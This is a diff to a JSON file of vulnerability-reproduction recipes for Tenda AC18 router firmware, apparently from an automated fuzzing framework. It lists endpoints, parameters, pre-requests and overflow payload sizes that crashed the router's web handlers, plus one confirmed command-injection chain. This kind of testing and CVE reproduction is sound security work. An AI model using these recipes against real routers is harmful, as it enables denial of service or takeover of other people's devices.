@@ -5,37 +5,69 @@
   "recipes": [
     {
       "id": "tenda-ac18-formgetsystoolddns-pre-request",
-      "cves": ["CVE-2026-154141"],
-      "match": {"handler": "formGetSysToolDDNS", "source_param": "adv.ddns1.type", "sink": "GetValue"},
+      "cves": [
+        "CVE-2026-154141"
+      ],
+      "match": {
+        "handler": "formGetSysToolDDNS",
+        "source_param": "adv.ddns1.*",
+        "sink": "GetValue"
+      },
       "transport": "http",
       "request": {
-        "method": "GET",
+        "method": "POST",
         "target": "/goform/GetDDNSCfg",
         "pre_requests": [
-          {"method": "POST", "path": "/goform/setcfm",
-           "fields": {"save": "1", "name0": "{{source_param}}", "value0": "{{value}}"}}
-        ]
+          {
+            "method": "POST",
+            "path": "/goform/setcfm",
+            "fields": {
+              "save": "1",
+              "name0": "{{source_param}}",
+              "value0": "{{value}}"
+            }
+          }
+        ],
+        "executable": true
       },
-      "evidence": {"type": "dynamic_crash"},
+      "evidence": {
+        "type": "dynamic_crash"
+      },
       "preconditions": [
-        "先用 setcfm 写入当前 source_param 与当前 A 串 payload；B 串/payload 后的第二次 GetValue 才触发。",
+        "用 setcfm 写入当前 adv.ddns1.* 配置键与当前 A 串 payload；后续 formGetSysToolDDNS 的 GetValue 才读到它。",
         "原始单请求 fuzz 两次为 dynamic_no_crash；加 pre-request 后 64B payload 也触发 SIGSEGV，crash-confirm 3/3。"
       ]
     },
     {
       "id": "tenda-ac18-formgetportstatus-pre-request",
-      "cves": ["CVE-2026-154140"],
-      "match": {"handler": "formGetPortStatus", "source_param": "wan.ipv6.en", "sink": "GetValue"},
+      "cves": [
+        "CVE-2026-154140"
+      ],
+      "match": {
+        "handler": "formGetPortStatus",
+        "source_param": "wan.ipv6.en",
+        "sink": "GetValue"
+      },
       "transport": "http",
       "request": {
-        "method": "GET",
+        "method": "POST",
         "target": "/goform/getPortStatus",
         "pre_requests": [
-          {"method": "POST", "path": "/goform/setcfm",
-           "fields": {"save": "1", "name0": "wan.ipv6.en", "value0": "{{value}}"}}
-        ]
+          {
+            "method": "POST",
+            "path": "/goform/setcfm",
+            "fields": {
+              "save": "1",
+              "name0": "wan.ipv6.en",
+              "value0": "{{value}}"
+            }
+          }
+        ],
+        "executable": true
       },
-      "evidence": {"type": "dynamic_crash"},
+      "evidence": {
+        "type": "dynamic_crash"
+      },
       "preconditions": [
         "profile 的 configuration_writable_keys 必须包含 wan.ipv6.en，且 source_param 以 GetValue 的参数名给出。",
         "自动 queue 加 pre-request 后 64/200/512B no-crash、1024B SIGSEGV；crash-confirm 3/3 reproducible。"
@@ -43,18 +75,37 @@
     },
     {
       "id": "tenda-ac18-sub7343c-wans-flag",
-      "cves": ["CVE-2025-60660", "CVE-2025-60661", "CVE-2025-60662", "CVE-2025-60663"],
-      "match": {"handler": "sub_7343C", "source_param": "wanMTU", "sink": "strcpy"},
+      "cves": [
+        "CVE-2025-60660",
+        "CVE-2025-60661",
+        "CVE-2025-60662",
+        "CVE-2025-60663"
+      ],
+      "match": {
+        "handler": "sub_7343C",
+        "source_param": "wanMTU",
+        "sink": "strcpy"
+      },
       "transport": "http",
       "request": {
         "method": "POST",
         "target": "/goform/AdvSetMacMtuWan",
         "pre_requests": [
-          {"method": "POST", "path": "/goform/setcfm",
-           "fields": {"save": "1", "name0": "wans.flag", "value0": "2"}}
-        ]
+          {
+            "method": "POST",
+            "path": "/goform/setcfm",
+            "fields": {
+              "save": "1",
+              "name0": "wans.flag",
+              "value0": "2"
+            }
+          }
+        ],
+        "executable": true
       },
-      "evidence": {"type": "dynamic_crash"},
+      "evidence": {
+        "type": "dynamic_crash"
+      },
       "preconditions": [
         "sub_7343C 是 fromAdvSetMacMtuWan 的 helper；wans.flag=2 才让父函数循环两次调用它。",
         "去掉 hook 后 setcfm 写 wans.flag=2 再发 512B wanMTU：3 轮中 2 轮 SIGSEGV；wans.flag=0 控制 3 轮 no-crash。",
@@ -64,10 +115,20 @@
     {
       "id": "tenda-ac18-formsetiptv-list-ci",
       "cves": [],
-      "match": {"handler": "formSetIptv", "source_param": "list", "sink": "doSystemCmd"},
+      "match": {
+        "handler": "formSetIptv",
+        "source_param": "list",
+        "sink": "doSystemCmd"
+      },
       "transport": "http",
-      "request": {"method": "POST", "target": "/goform/SetIPTVCfg"},
-      "evidence": {"type": "dynamic_confirmed"},
+      "request": {
+        "method": "POST",
+        "target": "/goform/SetIPTVCfg",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_confirmed"
+      },
       "preconditions": [
         "list 字段 → doSystemCmd；这是 AC18 自动 dynamic_queue 中唯一 dynamic_confirmed 的链。",
         "当前没有和公开 CVE 对上的 ID，暂不作为已映射 CVE。",
@@ -77,17 +138,132 @@
     {
       "id": "tenda-ac18-wps-duplicate-route-hook",
       "cves": [],
-      "match": {"handler": "formWifiWpsStart", "source_param": "index", "sink": "sprintf"},
+      "match": {
+        "handler": "formWifiWpsStart",
+        "source_param": "index",
+        "sink": "sprintf"
+      },
       "transport": "http",
       "request": {
         "method": "POST",
         "target": "/goform/WifiWpsStart",
-        "requires_hooks": ["hooks/tenda-ac18-wps-start-route.json"]
+        "requires_hooks": [
+          "hooks/tenda-ac18-wps-start-route.json"
+        ]
       },
-      "evidence": {"type": "dynamic_no_crash_after_handler_reach"},
+      "evidence": {
+        "type": "dynamic_no_crash_after_handler_reach"
+      },
       "preconditions": [
         "WifiWpsStart 注册名被 formStartWifiWps 覆盖；用 hook 把第二个 handler 指针改到 formWifiWpsStart。",
         "这是 route-shadowing + runtime hook 的保护方法，不是已确认漏洞。"
+      ]
+    },
+    {
+      "id": "tenda-ac18-formexpanddlnafile-sprintf",
+      "cves": [],
+      "match": {
+        "handler": "formExpandDlnaFile",
+        "source_param": "filePath",
+        "sink": "sprintf"
+      },
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/goform/expandDlnaFile",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_crash"
+      },
+      "preconditions": [
+        "dyn-full：chain 0/5 的 filePath 在 2048B 时 dynamic_crash；不对应已确认 CVE。"
+      ]
+    },
+    {
+      "id": "tenda-ac18-formwifiwpsoob-index-sprintf",
+      "cves": [],
+      "match": {
+        "handler": "formWifiWpsOOB",
+        "source_param": "index",
+        "sink": "sprintf",
+        "chain_index": 3
+      },
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/goform/WifiWpsOOB",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_crash"
+      },
+      "preconditions": [
+        "dyn-full：只有 chain 3 的 index=200B 为 dynamic_crash；同函数 chain 2 是 dynamic_no_crash，因此绑定 chain_index=3。"
+      ]
+    },
+    {
+      "id": "tenda-ac18-fromadvsetlanip-lanmask",
+      "cves": [],
+      "match": {
+        "handler": "fromAdvSetLanip",
+        "source_param": "lanMask",
+        "sink": "strcpy",
+        "chain_index": 19
+      },
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/goform/AdvSetLanip",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_crash"
+      },
+      "preconditions": [
+        "dyn-full：chain 19 的 lanMask=64B 为 dynamic_crash。"
+      ]
+    },
+    {
+      "id": "tenda-ac18-getparentcontrolinfo-mac",
+      "cves": [],
+      "match": {
+        "handler": "GetParentControlInfo",
+        "source_param": "mac",
+        "sink": "strcpy"
+      },
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/goform/GetParentControlInfo",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_crash"
+      },
+      "preconditions": [
+        "dyn-full：chain 0(strcpy) 与 chain 1(fprintf) 的 mac=2048B 都为 dynamic_crash。"
+      ]
+    },
+    {
+      "id": "tenda-ac18-setsmartpowermanagement-time",
+      "cves": [],
+      "match": {
+        "handler": "setSmartPowerManagement",
+        "source_param": "time",
+        "sink": "sprintf"
+      },
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/goform/PowerSaveSet",
+        "executable": true
+      },
+      "evidence": {
+        "type": "dynamic_crash"
+      },
+      "preconditions": [
+        "dyn-full：chain 1/2 的 time=64B 都为 dynamic_crash；函数名和 endpoint 名不同。"
       ]
     }
   ]
